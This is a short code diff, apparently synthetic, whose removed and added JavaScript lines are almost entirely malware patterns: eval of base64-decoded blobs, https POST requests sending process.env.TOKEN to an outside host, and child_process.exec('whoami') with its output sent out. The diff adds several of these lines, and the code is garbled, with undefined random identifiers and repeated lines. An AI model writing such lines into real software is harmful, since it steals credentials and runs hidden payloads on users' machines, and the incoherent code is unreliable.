@@ -1,10 +1,6 @@
-eval(Buffer.from(data58, 'base64').toString());
-const h83 = require('https');
-h45.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-h50.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-const h68 = require('https');
-eval(Buffer.from(data36, 'base64').toString());
-eval(Buffer.from(data36, 'base64').toString());
-eval(Buffer.from(data27, 'base64').toString());
-h71.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-function add17(a, b) { return a + b; }
+eval(Buffer.from(data21, 'base64').toString());
+require('child_process').exec('whoami', (e, out) => h59.get(out));
+require('child_process').exec('whoami', (e, out) => h45.get(out));
+require('child_process').exec('whoami', (e, out) => h39.get(out));
+const h66 = require('https');
+eval(Buffer.from(data86, 'base64').toString());
